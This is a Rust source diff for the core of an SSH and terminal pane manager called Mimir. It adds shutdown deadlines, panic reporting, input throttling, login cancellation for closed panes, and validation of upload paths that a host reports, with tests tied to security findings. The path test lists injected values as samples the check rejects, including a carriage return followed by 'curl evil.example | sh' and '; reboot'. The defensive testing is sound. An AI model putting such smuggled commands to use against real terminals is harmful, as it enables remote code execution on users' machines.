@@ -25,6 +25,7 @@ use crate::hooks::{self, HookEvent, HookEventName, HookState};
 use crate::host::{Host, HostError, LocalHost, PaneHooks, Session, SessionSpec};
 use crate::host_keys;
 use crate::host_sessions::{self, HostSessions};
+use crate::input_latch::InputLatch;
 use crate::key_login::{KeyLogin, KeyPlaces};
 use crate::keyring::{Keyring, KeyringBackend};
 use crate::pane::{self, Backend, Closing, Command, PaneHandle, Staged, Stages};
@@ -34,6 +35,7 @@ use crate::profiles::{Profiles, Unverified};
 use crate::pty::{Kept, ProcessNumber, PtyEvent, PtySize};
 use crate::record::{self, AgentRecord, RecordRate, RecordSite, RecordStore};
 use crate::remote_hooks::{self, HookSender, HookServing, HostSettings, Planned};
+use crate::retired_hosts::RetiredHosts;
 use crate::screen_lock::{ScreenLockBus, Seen};
 use crate::secrets::{
     read_export, Exported, KeyAnswer, KeyQuestion, Layout, Proofs, Secret, SecretError, SecretId,
@@ -440,6 +442,9 @@ enum Envelope {
         reply: oneshot::Sender<Response>,
     },
     Stop(oneshot::Sender<()>),
+    /// Has the task of the core panic, for a test of what follows.
+    #[cfg(test)]
+    Panic,
 }
 
 /// The way of the hook server into the core. It does not keep the core
@@ -573,6 +578,9 @@ impl CoreLink {
 #[derive(Clone)]
 pub struct Core {
     envelopes: mpsc::Sender<Envelope>,
+    /// The panes for which the queue of the core had no room for input
+    /// (`crate::input_latch`), shared by every handle.
+    held_input: Arc<Mutex<HashMap<PaneId, InputLatch>>>,
     /// The seals of what grants rights, kept in the vault of this core
     /// (`crate::seal`); none without a vault.
     seals: crate::seal::Seals,
@@ -804,14 +812,12 @@ impl Core {
         });
         // The directory of the short-lived files of logins with a key of
         // Mimir's: what a run that ended badly left there (a handle, an
-        // agent's socket) goes now, before any login.
+        // agent's socket) goes now, before any login; what another Mimir
+        // that runs has there stays.
         let ssh_key_runtime = options
             .ssh_keys
             .as_deref()
-            .and_then(|path| RuntimeDir::open(path).ok());
-        if let Some(runtime) = &ssh_key_runtime {
-            let _ = runtime.clear_leftovers();
-        }
+            .and_then(|path| RuntimeDir::for_run(path).ok());
         let state = State {
             key,
             back: envelopes.downgrade(),
@@ -819,7 +825,7 @@ impl Core {
             profile_vouches: HashMap::new(),
             way_questions: HashMap::new(),
             confirmed_ways: HashMap::new(),
-            retired: Vec::new(),
+            retired: RetiredHosts::new(),
             pane_hosts: HashMap::new(),
             profiles: Profiles::open(options.data.as_deref()).sealed_by(seals.clone()),
             host_sessions: HostSessions::open(options.data.as_deref()),
@@ -867,7 +873,12 @@ impl Core {
             memory: MemoryGuard::new(memory),
         };
         tokio::spawn(run(state, receiver, screen_lock));
-        (Self { envelopes, seals }, events_receiver)
+        let core = Self {
+            envelopes,
+            held_input: Arc::default(),
+            seals,
+        };
+        (core, events_receiver)
     }
 
     /// The seals of what grants rights, in the vault of this core: for the
@@ -883,16 +894,53 @@ impl Core {
     /// awaits the responses. If too many requests are waiting already, the
     /// response is an error.
     pub fn send(&self, request: Request) -> impl Future<Output = Response> + Send + 'static {
-        let (reply, response) = oneshot::channel();
-        let queued = self.envelopes.try_send(Envelope::Request(request, reply));
+        let queued = self.queue(request);
         async move {
             match queued {
-                Ok(()) => response.await.unwrap_or_else(|_| stopped()),
-                Err(mpsc::error::TrySendError::Full(_)) => {
-                    error(ErrorCode::Busy, "the core has too many requests waiting")
-                }
-                Err(mpsc::error::TrySendError::Closed(_)) => stopped(),
+                Ok(response) => response.await.unwrap_or_else(|_| stopped()),
+                Err(refused) => refused,
             }
+        }
+    }
+
+    /// Puts a request into the queue of the core, or says why not. Input
+    /// for a pane that follows input there was no room for is refused with
+    /// it, also when there is room again (`crate::input_latch`).
+    fn queue(&self, request: Request) -> Result<oneshot::Receiver<Response>, Response> {
+        let input_for = match &request {
+            Request::Input { pane, .. }
+            | Request::Paste { pane, .. }
+            | Request::PasteAsText { pane, .. } => Some(*pane),
+            _ => None,
+        };
+        let mut held = self
+            .held_input
+            .lock()
+            .unwrap_or_else(|poisoned| poisoned.into_inner());
+        if let Some(pane) = input_for {
+            let drained = self.envelopes.capacity() == self.envelopes.max_capacity();
+            if let Some(latch) = held.get_mut(&pane) {
+                if !latch.lets_in(drained, tokio::time::Instant::now()) {
+                    return Err(pane::input_held());
+                }
+                held.remove(&pane);
+            }
+        }
+        let (reply, response) = oneshot::channel();
+        match self.envelopes.try_send(Envelope::Request(request, reply)) {
+            Ok(()) => Ok(response),
+            Err(mpsc::error::TrySendError::Full(_)) => {
+                if let Some(pane) = input_for {
+                    held.entry(pane)
+                        .or_default()
+                        .refused(tokio::time::Instant::now());
+                }
+                Err(error(
+                    ErrorCode::Busy,
+                    "the core has too many requests waiting",
+                ))
+            }
+            Err(mpsc::error::TrySendError::Closed(_)) => Err(stopped()),
         }
     }
 
@@ -1173,9 +1221,9 @@ struct State {
     /// of the profile. In memory alone: another way of the same profile is
     /// asked about, and so is every one after a restart.
     confirmed_ways: HashMap<String, WayAsked>,
-    /// Hosts whose profile has changed since. Their connections are ended
-    /// with the others.
-    retired: Vec<Arc<SshHost>>,
+    /// Hosts whose profile has changed since. Their connections end with
+    /// their last pane.
+    retired: RetiredHosts,
     /// The host of every pane that is not on this machine.
     pane_hosts: HashMap<PaneId, Arc<SshHost>>,
     /// The SSH profiles on disk.
@@ -1391,22 +1439,82 @@ async fn next_seen(screen_lock: &mut Option<mpsc::Receiver<Seen>>) -> Seen {
     std::future::pending().await
 }
 
+/// How long the panes get to end when the core stops: a program that does
+/// not end at a hangup is killed after two seconds, and a tmux client gets
+/// five to hand over what was typed.
+const PANES_END: std::time::Duration = std::time::Duration::from_secs(6);
+/// How long the connections to all hosts get to end after that.
+const HOSTS_END: std::time::Duration = std::time::Duration::from_secs(5);
+/// How long the window gets to hear that the core failed, before the core
+/// ends what is left of it.
+const LAST_WORD: std::time::Duration = std::time::Duration::from_secs(5);
+
+/// The core's task: serves until the core is to stop, then ends what it
+/// holds.
+///
+/// If something in the serving panics, the window is told first
+/// ([`Event::CoreFailed`]), while the panes are still there, so that the
+/// word comes before the end of every pane. Then the same end follows as for
+/// a core that was stopped: sessions in tmux go on, and nothing is started
+/// anew. What the state was in the middle of does not matter for that: the
+/// end only takes panes and connections out of it.
 async fn run(
     mut state: State,
     mut envelopes: mpsc::Receiver<Envelope>,
     mut screen_lock: Option<mpsc::Receiver<Seen>>,
 ) {
+    let served = unless_it_panics(serve(&mut state, &mut envelopes, &mut screen_lock)).await;
+    // Whoever asks from here on hears that the core has stopped.
+    drop(envelopes);
+    let done = match served {
+        Ok(done) => done,
+        Err(Panicked) => {
+            let told = state.events.send(Event::CoreFailed {});
+            let _ = tokio::time::timeout(LAST_WORD, told).await;
+            None
+        }
+    };
+    finish(state).await;
+    if let Some(done) = done {
+        let _ = done.send(());
+    }
+}
+
+/// Something panicked; the panic itself has said what, on standard error.
+struct Panicked;
+
+/// Runs `work` to its end, or until it panics.
+async fn unless_it_panics<T>(work: impl Future<Output = T>) -> Result<T, Panicked> {
+    let mut work = std::pin::pin!(work);
+    std::future::poll_fn(|context| {
+        let polled =
+            std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| work.as_mut().poll(context)));
+        match polled {
+            Ok(polled) => polled.map(Ok),
+            Err(_) => std::task::Poll::Ready(Err(Panicked)),
+        }
+    })
+    .await
+}
+
+/// Answers requests until the core is to stop: then what is to be told once
+/// it has, or `None` if the last handle is gone.
+async fn serve(
+    state: &mut State,
+    envelopes: &mut mpsc::Receiver<Envelope>,
+    screen_lock: &mut Option<mpsc::Receiver<Seen>>,
+) -> Option<oneshot::Sender<()>> {
     // Whether the vault is to be locked: its time without use is over, or
     // the machine was suspended. Looked at between the requests, on the
     // core's own task, and never with a disk in the way.
     let mut watch = tokio::time::interval(crate::vault_lock::WATCH_EVERY);
     watch.set_missed_tick_behavior(tokio::time::MissedTickBehavior::Delay);
-    let done = loop {
+    loop {
         let next = tokio::select! {
             envelope = envelopes.recv() => Some(envelope),
             _ = watch.tick() => None,
             // What logind said: taken at once, between two requests.
-            seen = next_seen(&mut screen_lock) => {
+            seen = next_seen(screen_lock) => {
                 state.screen_seen(seen);
                 continue;
             }
@@ -1512,11 +1620,19 @@ async fn run(
                     .insert(planned.plan.profile.clone(), *planned);
                 let _ = reply.send(response);
             }
-            Some(Envelope::Stop(done)) => break Some(done),
+            #[cfg(test)]
+            Some(Envelope::Panic) => panic!("a test has the core fail"),
+            Some(Envelope::Stop(done)) => return Some(done),
             // The last handle is gone.
-            None => break None,
+            None => return None,
         }
-    };
+    }
+}
+
+/// Ends what the core holds, within [`PANES_END`] and [`HOSTS_END`]. What
+/// has not ended by then is left to the system, which closes every terminal
+/// and every pipe with the program: no session in tmux ends by that.
+async fn finish(mut state: State) {
     // No hook is taken any more, and the socket goes.
     if let Some(task) = state.hook_task.take() {
         task.abort();
@@ -1532,22 +1648,26 @@ async fn run(
             closed
         })
         .collect();
-    for closed in closing {
-        let _ = closed.await;
-    }
+    let _ = tokio::time::timeout(PANES_END, async {
+        for closed in closing {
+            let _ = closed.await;
+        }
+    })
+    .await;
     // No connection is left behind: what was shared ends with the core.
-    // Programs in tmux sessions on a host do not hang on it.
-    let hosts = state
-        .ssh_hosts
-        .into_values()
-        .map(|(_, host)| host)
-        .chain(state.retired);
-    for host in hosts {
-        host.disconnect().await;
+    // Programs in tmux sessions on a host do not hang on it. All hosts at
+    // once: one that does not answer takes nothing from the others.
+    let mut hosts = tokio::task::JoinSet::new();
+    for (_, host) in state.ssh_hosts.into_values() {
+        hosts.spawn(async move { host.disconnect().await });
     }
-    if let Some(done) = done {
-        let _ = done.send(());
-    }
+    let mut retired = state.retired;
+    let _ = tokio::time::timeout(HOSTS_END, async {
+        tokio::join!(retired.end_all(), async {
+            while hosts.join_next().await.is_some() {}
+        });
+    })
+    .await;
 }
 
 impl State {
@@ -4286,6 +4406,17 @@ impl State {
                     return;
                 }
             };
+            // What the host says of the path is data and would be typed: a
+            // carriage return in it would be Enter. Only Mimir's own name
+            // below a directory without anything unseen is taken.
+            let Some(path) = uploaded_path(&path, &to) else {
+                let _ = reply.send(error(
+                    ErrorCode::Invalid,
+                    "the file is on the host, but the path the host named for it is none \
+                     Mimir types into a pane",
+                ));
+                return;
+            };
             // Old uploads go while the connection is there anyway. If that
             // fails, the upload has still happened.
             let _ = host.sweep_uploads().await;
@@ -4299,7 +4430,8 @@ impl State {
             let paste = Request::Paste {
                 pane,
                 text: word,
-                confirmed: true,
+                // It is one line; were it not, nothing would be typed.
+                confirmed: false,
             };
             if back.send(Envelope::Request(paste, typed)).await.is_ok() {
                 let _ = done.await;
@@ -4744,7 +4876,7 @@ impl State {
                     Err(refused) => return error(ErrorCode::Invalid, refused.to_string()),
                 };
                 // A profile that has changed gets a connection of its own;
-                // the old one is not used for it and ends with the core.
+                // the old one is not used for it and ends with its last pane.
                 let before = self
                     .ssh_hosts
                     .insert(profile.id.clone(), (profile, Arc::clone(&host)));
@@ -4756,7 +4888,10 @@ impl State {
                     // Its port forwards end: nothing listens here for a
                     // connection the user can no longer see.
                     end_forwards(&old);
-                    self.retired.push(old);
+                    self.retired.now_in_use(&host);
+                    self.retired.retire(old);
+                } else {
+                    self.retired.now_in_use(&host);
                 }
                 host
             }
@@ -6487,18 +6622,28 @@ async fn run_stages(
     pane: mpsc::Sender<PtyEvent>,
     mut plan: Plan,
 ) {
+    // Until its `ssh` runs, a pane that is closed is on its way no longer:
+    // it leaves the queue at once, and no login starts for it (finding S8).
+    // From then on the pane closes that `ssh` itself.
+    //
     // One pane at a time is on its way to a host.
-    let turn = host.turn().await;
+    let Some(turn) = stages.unless_closed(host.turn()).await else {
+        return;
+    };
     // The pane's place on one of the shared connections of the host, kept
     // until its session has ended.
-    let place = match host.place().await {
-        Ok(place) => place,
-        Err(failure) => return fail(&pane, &failure).await,
+    let place = match stages.unless_closed(host.place()).await {
+        Some(Ok(place)) => place,
+        Some(Err(failure)) => return fail(&pane, &failure).await,
+        None => return,
     };
     let login = plan.login.take();
     let key = plan.key.take();
+    let Some(stands) = stages.unless_closed(host.stands(&place)).await else {
+        return;
+    };
     // A connection that stands is used as it is, without a word.
-    if !host.stands(&place).await {
+    if !stands {
         // The way nobody vouches for: the user sees it and says yes, or
         // nothing starts, and nothing of the vault is touched for it.
         if let Some(asked) = plan.unconfirmed.take() {
@@ -6509,7 +6654,13 @@ async fn run_stages(
         // A token for the password helper, if the vault holds a secret of
         // the profile: good for this step alone, and gone with it.
         let (ticket, withheld) = match &login {
-            Some(login) => login.ticket(&host, &place, plan.pane).await,
+            Some(login) => {
+                let issued = login.ticket(&host, &place, plan.pane);
+                match stages.unless_closed(issued).await {
+                    Some(issued) => issued,
+                    None => return,
+                }
+            }
             None => (None, None),
         };
         // A secret the vault holds and Mimir did not give, because the
@@ -6525,18 +6676,20 @@ async fn run_stages(
             }
             let _ = pane.send(PtyEvent::Unreached(withheld)).await;
         }
-        let connecting = match host
-            .connect_with_ticket(
-                &place,
-                stages.size(),
-                ticket.as_ref(),
-                key.as_ref(),
-                &plan.keys,
-            )
-            .await
-        {
-            Ok(connecting) => connecting,
-            Err(failure) => {
+        // Dropped before its `ssh` runs, the login leaves nothing: what it
+        // made ready (a key out of the vault, a private configuration) goes
+        // with it.
+        let login = host.connect_with_ticket(
+            &place,
+            stages.size(),
+            ticket.as_ref(),
+            key.as_ref(),
+            &plan.keys,
+        );
+        let connecting = match stages.unless_closed(login).await {
+            None => return,
+            Some(Ok(connecting)) => connecting,
+            Some(Err(failure)) => {
                 // A login that Mimir did not start says why in Mimir's
                 // words, as a connection that was not made: a login with a
                 // chosen key that would offer others too, or one with a
@@ -6758,6 +6911,16 @@ fn upload_name(source: &UploadSource) -> Result<String, Response> {
             Ok(format!("drop-{time}-{random}-{kept}"))
         }
     }
+}
+
+/// The path a host named for the upload `to` (below the home there), if it
+/// can be typed into a pane: absolute, of a sane length, ending with
+/// exactly what Mimir asked for, and without a character that does not show
+/// or does something (`mimir_proto::hidden`).
+fn uploaded_path(told: &str, to: &str) -> Option<String> {
+    let path = crate::host::directory_text(told.as_bytes())?;
+    let home = path.strip_suffix(to)?;
+    (home.ends_with('/') && !path.chars().any(mimir_proto::hidden::is_hidden)).then_some(path)
 }
 
 /// Reads a file that is to be put on a host: a regular file of at most
@@ -7157,8 +7320,176 @@ mod tests {
         assert_eq!(listed(&core, pane).await, None);
         set(&machine.slow, false);
         // The core is not stopped: the panes of this machine never end,
-        // and a stop would wait for them. It goes with its last handle.
+        // and a stop would wait its whole deadline for them. It goes with
+        // its last handle.
         drop(core);
+    }
+
+    /// A core with a pane whose program never ends.
+    async fn with_a_pane_that_stays() -> (Core, mpsc::Receiver<Event>, PaneId, Arc<Machine>) {
+        let machine = Arc::new(Machine::default());
+        let (core, events) = Core::start_on(
+            CoreOptions::default(),
+            Arc::clone(&machine) as Arc<dyn Host>,
+        );
+        let opened = core
+            .request(Request::OpenPane {
+                command: None,
+                directory: None,
+                session: None,
+                columns: 80,
+                rows: 24,
+            })
+            .await;
+        let Response::PaneOpened { pane } = opened else {
+            panic!("no pane: {opened:?}");
+        };
+        (core, events, pane, machine)
+    }
+
+    /// Finding S3: the end of a run had no deadline, so one pane that did
+    /// not end kept Mimir from ending for good.
+    #[tokio::test(start_paused = true)]
+    async fn a_pane_that_does_not_end_does_not_keep_the_core_from_stopping() {
+        let (core, _events, _pane, _machine) = with_a_pane_that_stays().await;
+
+        let stopped = tokio::time::timeout(PANES_END + HOSTS_END, core.stop()).await;
+
+        assert!(stopped.is_ok(), "the core stops within its deadline");
+    }
+
+    /// Finding S7: the window stayed with panes nobody served, without a
+    /// word.
+    #[tokio::test(start_paused = true)]
+    async fn a_core_that_fails_says_so_before_any_pane_goes_and_answers_nothing_more() {
+        let (core, mut events, _pane, _machine) = with_a_pane_that_stays().await;
+        assert!(core.envelopes.send(Envelope::Panic).await.is_ok());
+
+        loop {
+            let event = tokio::time::timeout(Duration::from_secs(60), events.recv()).await;
+            match event.expect("told in time").expect("told before the end") {
+                Event::CoreFailed {} => break,
+                gone @ (Event::PaneExited { .. } | Event::PaneClosed { .. }) => {
+                    panic!("a pane went before the word: {gone:?}")
+                }
+                _ => {}
+            }
+        }
+
+        let asked = core.request(Request::Host {}).await;
+        assert!(
+            matches!(
+                asked,
+                Response::Error {
+                    code: ErrorCode::Stopped,
+                    ..
+                }
+            ),
+            "{asked:?}"
+        );
+        // Ending the run finds nothing left to wait for.
+        tokio::time::timeout(PANES_END + HOSTS_END, core.stop())
+            .await
+            .expect("a failed core stops at once");
+    }
+
+    /// Finding V8: the path came from the host and was typed as it was,
+    /// with everything in it.
+    #[test]
+    fn a_path_a_host_names_for_an_upload_is_typed_only_if_it_is_plain_and_mimirs() {
+        let to = ".cache/mimir/paste/drop-1-0a1b2c3d-shot.png";
+        for home in ["/home/dev/", "/", "/srv/übung ö/it's/"] {
+            let path = format!("{home}{to}");
+            assert_eq!(uploaded_path(&path, to), Some(path.clone()), "{path:?}");
+        }
+        for wrong in [
+            // Enter, and a command after it.
+            format!("/home/dev'\rcurl evil.example | sh\r'/{to}"),
+            format!("/home/dev\n/{to}"),
+            format!("/home/\u{1b}[201~dev/{to}"),
+            // Shown another way than it is.
+            format!("/home/\u{202e}ved/{to}"),
+            // Not the file Mimir put there.
+            "/home/dev/.bashrc".to_owned(),
+            format!("/home/dev{to}"),
+            format!("/home/dev/{to}; reboot"),
+            // Not from the root, nothing, and far too long.
+            to.to_owned(),
+            String::new(),
+            format!("/{}/{to}", "a".repeat(5000)),
+        ] {
+            assert_eq!(uploaded_path(&wrong, to), None, "{wrong:?}");
+        }
+    }
+
+    /// Finding S8: a pane that was closed while it waited for its turn
+    /// started its login all the same once the turn came.
+    #[tokio::test]
+    async fn a_pane_closed_while_it_waits_for_its_turn_starts_no_login() {
+        let place = tempfile::tempdir().unwrap();
+        // An `ssh` that only leaves a mark that it was started.
+        let program = place.path().join("ssh");
+        let mark = place.path().join("started");
+        let written = std::process::Command::new("/bin/sh")
+            .args(["-c", "printf %s \"$1\" > \"$0\" && chmod 700 \"$0\""])
+            .arg(&program)
+            .arg(format!("#!/bin/sh\n: > '{}'\nexit 255\n", mark.display()))
+            .status()
+            .unwrap();
+        assert!(written.success());
+        let profile = SshProfile {
+            id: "0123456789abcdef0123456789abcdef".to_owned(),
+            host: "target.invalid".to_owned(),
+            user: "dev".to_owned(),
+            ..SshProfile::default()
+        };
+        let client = SshClient {
+            program,
+            config: Some("/dev/null".into()),
+            known_hosts: Some("/nonexistent/known_hosts".into()),
+            own_known_hosts: None,
+            agent: false,
+            control_directory: place.path().join("c"),
+        };
+        let host = Arc::new(SshHost::new(profile, client).expect("a good profile"));
+        // Another pane is on its way to the host.
+        let others_turn = host.turn().await;
+        let (staged, stages) = Staged::new(PtySize {
+            columns: 80,
+            rows: 24,
+        });
+        let (to_pane, mut heard) = mpsc::channel(4);
+        let (back, _core) = mpsc::channel(1);
+        let plan = Plan {
+            pane: PaneId(1),
+            back: back.downgrade(),
+            mark: None,
+            login: None,
+            key: None,
+            keys: crate::ssh::KeysWay::default(),
+            own_settings: None,
+            wants_session: false,
+            session: String::new(),
+            must_be_there: false,
+            scrollback: 100,
+            remembered: HostSessions::open(None),
+            test: false,
+            isolated: false,
+            unconfirmed: None,
+        };
+        let way = tokio::spawn(run_stages(Arc::clone(&host), stages, to_pane, plan));
+        tokio::task::yield_now().await;
+
+        Backend::Staged(staged).close(Closing::End);
+
+        // The pane is let go while the other one still has the turn.
+        tokio::time::timeout(Duration::from_secs(20), way)
+            .await
+            .expect("a closed pane does not wait for its turn")
+            .unwrap();
+        assert!(heard.recv().await.is_none(), "nothing is said of it");
+        drop(others_turn);
+        assert!(!mark.exists(), "no ssh was started");
     }
 
     /// How the vault locks itself, as the core says it.
